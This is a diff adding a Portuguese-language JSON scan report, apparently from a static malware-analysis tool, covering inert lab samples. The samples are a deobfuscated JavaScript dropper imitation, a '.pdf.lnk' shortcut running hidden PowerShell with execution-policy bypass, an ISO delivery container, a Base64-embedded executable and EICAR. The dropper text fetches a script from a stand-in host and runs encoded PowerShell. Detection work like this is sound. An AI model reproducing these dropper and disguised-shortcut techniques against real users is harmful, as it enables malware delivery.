+                  "titulo": "3 camada(s) de ofuscação revertida(s) estaticamente",
+                  "peso": 10,
+                  "detalhe": "PowerShell -EncodedCommand (Base64 + UTF-16LE), String.fromCharCode, Concatenação de strings desfeita",
+                  "mitre": "T1140"
+                },
+                {
+                  "categoria": "yara",
+                  "titulo": "Regra YARA: PowerShell_EncodedCommand",
+                  "peso": 25,
+                  "detalhe": "PowerShell com -EncodedCommand e janela oculta [$ps@0x16e, $enc@0x192, $hid@0x17e]",
+                  "mitre": "T1027"
+                },
+                {
+                  "categoria": "yara",
+                  "titulo": "Regra YARA: JS_VBS_Dropper_Pattern",
+                  "peso": 25,
+                  "detalhe": "Script WSH que cria shell e grava/roda arquivos [$a1@0xdd, $a2@0xce, $b1@0x168]",
+                  "mitre": "T1059.007"
+                }
+              ],
+              "iocs": {
+                "urls": [
+                  "http://cdn-notas.exemplo.invalid/boleto.ps1"
+                ]
+              },
+              "detalhes": {
+                "entropia_classe": "normal",
+                "script": {
+                  "linhas": 11,
+                  "maior_linha": 195
+                },
+                "desofuscado": [
+                  {
+                    "tecnica": "PowerShell -EncodedCommand (Base64 + UTF-16LE)",
+                    "conteudo": "Write-Host 'Amostra inerte do laboratorio Desmonta'"
+                  },
+                  {
+                    "tecnica": "String.fromCharCode",
+                    "conteudo": "powershell"
+                  },
+                  {
+                    "tecnica": "Concatenação de strings desfeita",
+                    "conteudo": "// AMOSTRA INERTE DO LABORATÓRIO DESMONTA — a única instrução real é o Echo no final.\n/*\n  Imitação didática de um dropper JavaScript (padrão visto em campanhas de \"nota fiscal\"):\n  var sh = new ActiveXObject(\"WScript.Shell\");\n  var x = new ActiveXObject(\"MSXML2.XMLHTTP\");\n  x.open(\"GET\", \"http://cdn-notas.exemplo.invalid/boleto.ps1\", false);\n  sh.Run(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAGkAbgBlAHIAdABlACAAZABvACAAbABhAGIAbwByAGEAdABvAHIAaQBvACAARABlAHMAbQBvAG4AdABhACcA \", 0);\n  var k = String.fromCharCode(112,111,119,101,114,115,104,101,108,108);\n  var p = \"Wscript.Shell\";\n*/\nWScript.Echo(\"Amostra de laboratorio do Desmonta - nada foi executado.\");\n"
+                  }
+                ],
+                "perfil_entropia": [
+                  5.51
+                ]
+              },
+              "filhos": [],
+              "profundidade": 2,
+              "pontuacao": 100,
+              "pontuacao_propria": 100,
+              "veredito": "ALTO RISCO"
+            }
+          ],
+          "profundidade": 1,
+          "pontuacao": 100,
+          "pontuacao_propria": 20,
+          "veredito": "ALTO RISCO"
+        }
+      ],
+      "profundidade": 0,
+      "pontuacao": 100,
+      "pontuacao_propria": 5,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/10_config.txt",
+      "tamanho": 144121,
+      "hashes": {
+        "md5": "c190a5ba152dc8c353253d7bb3d0f434",
+        "sha1": "760d9e81e199ec86c6ae91fb39008fc2d292fd47",
+        "sha256": "293f3237cec14efff461379ef82d89cf89edd48dda03c92480e5e33730fccdcf"
+      },
+      "tipo_real": "texto",
+      "descricao_tipo": "Arquivo de texto",
+      "extensao": ".txt",
+      "entropia": 5.102,
+      "achados": [
+        {
+          "categoria": "script",
+          "titulo": "Linha com 144049 caracteres (código esmagado/ofuscado)",
+          "peso": 10,
+          "detalhe": "",
+          "mitre": "T1027"
+        },
+        {
+          "categoria": "oculto",
+          "titulo": "Executável codificado em Base64 (offset 0x4c, 108032 bytes)",
+          "peso": 40,
+          "detalhe": "",
+          "mitre": "T1027"
+        },
+        {
+          "categoria": "yara",
+          "titulo": "Regra YARA: PE_Em_Base64",
+          "peso": 30,
+          "detalhe": "Cabeçalho MZ codificado em Base64 (TVqQ / TVpQ / TVoA) [$b1@0x4c]",
+          "mitre": "T1027"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "normal",
+        "script": {
+          "linhas": 4,
+          "maior_linha": 144049
+        },
+        "perfil_entropia": [
+          4.85,
+          5.51,
+          5.55,
+          5.52,
+          5.51,
+          5.48,
+          5.41,
+          5.31,
+          5.48,
+          5.54,
+          5.53,
+          5.55,
+          5.57,
+          5.47,
+          5.54,
+          5.35,
+          5.56,
+          5.49,
+          5.53,
+          5.46,
+          3.8,
+          3.63,
+          4.4,
+          4.73,
+          4.83,
+          1.41,
+          2.34,
+          3.76,
+          4.87,
+          4.21,
+          4.61,
+          4.7,
+          3.87,
+          4.57,
+          4.84,
+          0.03
+        ]
+      },
+      "filhos": [
+        {
+          "caminho": "samples/geradas/10_config.txt!/[base64@0x4c].bin",
+          "tamanho": 108032,
+          "hashes": {
+            "md5": "19d621a4b2d26d8fa8002548a1b04a32",
+            "sha1": "0d0c5e3b06f56ad12a77da46ab3fdab81acda628",
+            "sha256": "81a618f21cb87db9076134e70388b6e9cb7c2106739011b6a51772d22cae06b7"
+          },
+          "tipo_real": "pe",
+          "descricao_tipo": "Executável Windows (PE/MZ)",
+          "extensao": ".bin",
+          "entropia": 6.087,
+          "achados": [
+            {
+              "categoria": "pe",
+              "titulo": "Executável SEM assinatura digital",
+              "peso": 8,
+              "detalhe": "",
+              "mitre": "T1553.002"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de anti-debug",
+              "peso": 1,
+              "detalhe": "IsDebuggerPresent",
+              "mitre": "T1622"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de checagem de tempo (anti-sandbox)",
+              "peso": 1,
+              "detalhe": "GetTickCount",
+              "mitre": "T1497.003"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de execução de comandos",
+              "peso": 2,
+              "detalhe": "CreateProcessW",
+              "mitre": "T1106"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de resolução dinâmica de APIs",
+              "peso": 3,
+              "detalhe": "GetProcAddress, LoadLibraryW",
+              "mitre": "T1027.007"
+            },
+            {
+              "categoria": "pe",
+              "titulo": "Nome original declarado é 't64.exe' (arquivo foi renomeado)",
+              "peso": 3,
+              "detalhe": "",
+              "mitre": ""
+            }
+          ],
+          "iocs": {},
+          "detalhes": {
+            "entropia_classe": "normal",
+            "pe": {
+              "arquitetura": "x64 (64 bits)",
+              "dll": false,
+              "subsistema": "console",
+              "entry_point": "0x427c",
+              "image_base": "0x140000000",
+              "compilado_em": "2022-08-06T06:41:05+00:00",
+              "dotnet": false,
+              "assinado": false,
+              "secoes": [
+                {
+                  "nome": ".text",
+                  "virtual_size": 60961,
+                  "raw_size": 61440,
+                  "entropia": 6.39,
+                  "permissoes": "R-X"
+                },
+                {
+                  "nome": ".rdata",
+                  "virtual_size": 14404,
+                  "raw_size": 14848,
+                  "entropia": 4.84,
+                  "permissoes": "R--"
+                },
+                {
+                  "nome": ".data",
+                  "virtual_size": 16708,
+                  "raw_size": 5120,
+                  "entropia": 1.98,
+                  "permissoes": "RW-"
+                },
+                {
+                  "nome": ".pdata",
+                  "virtual_size": 2880,
+                  "raw_size": 3072,
+                  "entropia": 4.62,
+                  "permissoes": "R--"
+                },
+                {
+                  "nome": ".rsrc",
+                  "virtual_size": 21492,
+                  "raw_size": 21504,
+                  "entropia": 5.48,
+                  "permissoes": "R--"
+                },
+                {
+                  "nome": ".reloc",
+                  "virtual_size": 852,
+                  "raw_size": 1024,
+                  "entropia": 2.55,
+                  "permissoes": "R--"
+                }
+              ],
+              "secao_entry_point": ".text",
+              "dlls_importadas": [
+                "kernel32.dll",
+                "shlwapi.dll"
+              ],
+              "total_imports": 86,
+              "imphash": "c51d659b4b1142d4af3795d09f1d63f7",
+              "apis_suspeitas": {
+                "anti-debug": [
+                  "IsDebuggerPresent"
+                ],
+                "resolução dinâmica de APIs": [
+                  "GetProcAddress",
+                  "LoadLibraryW"
+                ],
+                "execução de comandos": [
+                  "CreateProcessW"
+                ],
+                "checagem de tempo (anti-sandbox)": [
+                  "GetTickCount"
+                ]
+              },
+              "recursos": [
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 744,
+                  "entropia": 4.41
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 296,
+                  "entropia": 4.4
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 2216,
+                  "entropia": 5.26
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 1384,
+                  "entropia": 4.91
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 9640,
+                  "entropia": 5.22
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 4264,
+                  "entropia": 5.14
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 1128,
+                  "entropia": 5.32
+                },
+                {
+                  "tipo": "RT_GROUP_ICON",
+                  "tamanho": 104,
+                  "entropia": 2.79
+                },
+                {
+                  "tipo": "RT_VERSION",
+                  "tamanho": 776,
+                  "entropia": 3.39
+                },
+                {
+                  "tipo": "RT_MANIFEST",
+                  "tamanho": 346,
+                  "entropia": 4.8
+                }
+              ],
+              "versao": {
+                "CompanyName": "Simple Launcher User",
+                "FileDescription": "Simple Launcher Executable",
+                "FileVersion": "1.1.0.14",
+                "InternalName": "t64.exe",
+                "LegalCopyright": "Copyright (C) Simple Launcher User",
+                "OriginalFilename": "t64.exe",
+                "ProductName": "Simple Launcher",
+                "ProductVersion": "1.1.0.14"
+              }
+            },
+            "total_strings": 599,
+            "extraido_por": "desmonta (payload escondido)"
+          },
+          "filhos": [],
+          "profundidade": 1,
+          "pontuacao": 18,
+          "pontuacao_propria": 18,
+          "veredito": "BAIXO"
+        }
+      ],
+      "profundidade": 0,
+      "pontuacao": 80,
+      "pontuacao_propria": 80,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/11_eicar.com",
+      "tamanho": 68,
+      "hashes": {
+        "md5": "44d88612fea8a8f36de82e1278abb02f",
+        "sha1": "3395856ce81f2b7382dee72602f798b642f14140",
+        "sha256": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"
+      },
+      "tipo_real": "texto",
+      "descricao_tipo": "Arquivo de texto",
+      "extensao": ".com",
+      "entropia": 4.872,
+      "achados": [
+        {
+          "categoria": "identidade",
+          "titulo": "Extensão '.com' é executada diretamente pelo Windows",
+          "peso": 5,
+          "detalhe": "",
+          "mitre": ""
+        },
+        {
+          "categoria": "yara",
+          "titulo": "Regra YARA: EICAR_Arquivo_Teste",
+          "peso": 60,
+          "detalhe": "Arquivo de teste padrão EICAR (não é malware, existe para testar antivírus) [$e@0x0]",
+          "mitre": ""
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "normal",
+        "script": {
+          "linhas": 1,
+          "maior_linha": 68
+        },
+        "perfil_entropia": [
+          4.87
+        ]
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 65,
+      "pontuacao_propria": 65,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/13_curriculo.pdf.lnk",
+      "tamanho": 638,
+      "hashes": {
+        "md5": "0dd3427dab5913ca209e43b05e105a9f",
+        "sha1": "c069809fe0d8610a47e646dac1cc3c87fbdf1179",
+        "sha256": "d369acd62894b58e074094bcca7415bfea4c7b5007ebc93131fbb34b17f4bc2b"
+      },
+      "tipo_real": "lnk",
+      "descricao_tipo": "Atalho do Windows (LNK)",
+      "extensao": ".lnk",
+      "entropia": 3.013,
+      "achados": [
+        {
+          "categoria": "identidade",
+          "titulo": "Dupla extensão: parece '.pdf', mas é '.lnk'",
+          "peso": 35,
+          "detalhe": "13_curriculo.pdf.lnk",
+          "mitre": "T1036.007"
+        },
+        {
+          "categoria": "identidade",
+          "titulo": "Extensão '.lnk' é executada diretamente pelo Windows",
+          "peso": 5,
+          "detalhe": "",
+          "mitre": ""
+        },
+        {
+          "categoria": "lnk",
+          "titulo": "Atalho aponta para interpretador/LOLBin em vez de um documento",
+          "peso": 30,
+          "detalhe": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe |                                                             -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAG",
+          "mitre": "T1204.002"
+        },
+        {
+          "categoria": "lnk",
+          "titulo": "Argumentos com muitos espaços (escondem o comando na janela de propriedades)",
+          "peso": 15,
+          "detalhe": "",
+          "mitre": "T1036"
+        },
+        {
+          "categoria": "lnk",
+          "titulo": "PowerShell com janela oculta",
+          "peso": 15,
+          "detalhe": "-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC",
+          "mitre": "T1564.003"
+        },
+        {
+          "categoria": "lnk",
+          "titulo": "Bypass da política de execução do PowerShell",
+          "peso": 15,
+          "detalhe": "-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0",
+          "mitre": "T1059.001"
+        },
+        {
+          "categoria": "yara",
+          "titulo": "Regra YARA: LNK_Executa_Interpretador",
+          "peso": 30,
+          "detalhe": "Atalho .lnk que chama PowerShell/cmd/mshta [$p1@0x82]",
+          "mitre": "T1204.002"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "baixa",
+        "lnk_strings": [
+          "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "                                                            -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAGkAbgBlAHIAdABlACAAZABvACAAbABhAGIAbwByAGEAdABvAHIAaQBvACAARABlAHMAbQBvAG4AdABhACcA"
+        ],
+        "perfil_entropia": [
+          3.01
+        ]
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 100,
+      "pontuacao_propria": 100,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/14_documentos.iso",
+      "tamanho": 65536,
+      "hashes": {
+        "md5": "5b7920dd7723f8ea02712b5a1feae6b7",
+        "sha1": "e494c788c2b9add2afd4fbe4bb5d9a9f164e018e",
+        "sha256": "bb70f46ab8e38512c3c79ddc857dd38b024ba2d96ea1fda937882302c5f198fe"
+      },
+      "tipo_real": "iso",
+      "descricao_tipo": "Imagem de disco ISO",
+      "extensao": ".iso",
+      "entropia": 0.348,
+      "achados": [
+        {
+          "categoria": "strings",
+          "titulo": "PowerShell com janela oculta",
+          "peso": 15,
+          "detalhe": "-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC",
+          "mitre": "T1564.003"
+        },
+        {
+          "categoria": "strings",
+          "titulo": "Bypass da política de execução do PowerShell",
+          "peso": 15,
+          "detalhe": "-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0",
+          "mitre": "T1059.001"
+        },
+        {
+          "categoria": "conteiner",
+          "titulo": "Imagem ISO entregue como download: técnica clássica para driblar o Mark-of-the-Web (MOTW)",
+          "peso": 15,
+          "detalhe": "",
+          "mitre": "T1553.005"
+        },
+        {
+          "categoria": "conteiner",
+          "titulo": "Contêiner entrega 1 arquivo(s) executável(is)/script(s)",
+          "peso": 10,
+          "detalhe": "Curriculo.pdf.lnk",
+          "mitre": "T1204.002"
+        },
+        {
+          "categoria": "conteiner",
+          "titulo": "Poucos arquivos e um deles executável: padrão de entrega de malware",
+          "peso": 10,
+          "detalhe": "",
+          "mitre": "T1566.001"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "baixa",
+        "total_strings": 25,
+        "perfil_entropia": [
+          -0.0,
+          -0.0,
+          -0.0,
+          -0.0,
+          -0.0,
+          -0.0,
+          -0.0,
+          -0.0,
+          1.63,
+          0.02,
+          0.01,
+          0.01,
+          0.01,
+          0.01,
+          0.45,
+          0.72
+        ]
+      },
+      "filhos": [
+        {
+          "caminho": "samples/geradas/14_documentos.iso!/LEIA.txt",
+          "tamanho": 17,
+          "hashes": {
+            "md5": "c06130e21e12c6166f9eba34c3529121",
+            "sha1": "8907a60c84d2dbb212b2a26e611e9551bf4f642b",
+            "sha256": "a4b760b2ead279bcd17c46e7893d7145b2c2fe9452f378f7109960debd327bef"
+          },
+          "tipo_real": "texto",
+          "descricao_tipo": "Arquivo de texto",
+          "extensao": ".txt",
+          "entropia": 3.337,
+          "achados": [],
+          "iocs": {},
+          "detalhes": {
+            "entropia_classe": "baixa",
+            "script": {
+              "linhas": 1,
+              "maior_linha": 17
+            },
+            "perfil_entropia": [
+              3.34
+            ]
+          },
+          "filhos": [],
+          "profundidade": 1,
+          "pontuacao": 0,
+          "pontuacao_propria": 0,
+          "veredito": "SEM INDÍCIOS"
+        },
+        {
+          "caminho": "samples/geradas/14_documentos.iso!/Curriculo.pdf.lnk",
+          "tamanho": 638,
+          "hashes": {
+            "md5": "0dd3427dab5913ca209e43b05e105a9f",
+            "sha1": "c069809fe0d8610a47e646dac1cc3c87fbdf1179",
+            "sha256": "d369acd62894b58e074094bcca7415bfea4c7b5007ebc93131fbb34b17f4bc2b"
+          },
+          "tipo_real": "lnk",
+          "descricao_tipo": "Atalho do Windows (LNK)",
+          "extensao": ".lnk",
+          "entropia": 3.013,
+          "achados": [
+            {
+              "categoria": "identidade",
+              "titulo": "Dupla extensão: parece '.pdf', mas é '.lnk'",
+              "peso": 35,
+              "detalhe": "Curriculo.pdf.lnk",
+              "mitre": "T1036.007"
+            },
+            {
+              "categoria": "identidade",
+              "titulo": "Extensão '.lnk' é executada diretamente pelo Windows",
+              "peso": 5,
+              "detalhe": "",
+              "mitre": ""
+            },
+            {
+              "categoria": "lnk",
+              "titulo": "Atalho aponta para interpretador/LOLBin em vez de um documento",
+              "peso": 30,
+              "detalhe": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe |                                                             -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAG",
+              "mitre": "T1204.002"
+            },
+            {
+              "categoria": "lnk",
+              "titulo": "Argumentos com muitos espaços (escondem o comando na janela de propriedades)",
+              "peso": 15,
+              "detalhe": "",
+              "mitre": "T1036"
+            },
+            {
+              "categoria": "lnk",
+              "titulo": "PowerShell com janela oculta",
+              "peso": 15,
+              "detalhe": "-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC",
+              "mitre": "T1564.003"
+            },
+            {
+              "categoria": "lnk",
+              "titulo": "Bypass da política de execução do PowerShell",
+              "peso": 15,
+              "detalhe": "-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0",
+              "mitre": "T1059.001"
+            },
+            {
+              "categoria": "yara",
+              "titulo": "Regra YARA: LNK_Executa_Interpretador",
+              "peso": 30,
+              "detalhe": "Atalho .lnk que chama PowerShell/cmd/mshta [$p1@0x82]",
+              "mitre": "T1204.002"
+            }
+          ],
+          "iocs": {},
+          "detalhes": {
+            "entropia_classe": "baixa",
+            "lnk_strings": [
+              "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "                                                            -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAGkAbgBlAHIAdABlACAAZABvACAAbABhAGIAbwByAGEAdABvAHIAaQBvACAARABlAHMAbQBvAG4AdABhACcA"
+            ],
+            "perfil_entropia": [
+              3.01
+            ]
+          },
+          "filhos": [],
+          "profundidade": 1,
+          "pontuacao": 100,
+          "pontuacao_propria": 100,
+          "veredito": "ALTO RISCO"
+        }
+      ],
+      "profundidade": 0,
+      "pontuacao": 100,
+      "pontuacao_propria": 65,
+      "veredito": "ALTO RISCO"
+    }
+  ]
+}
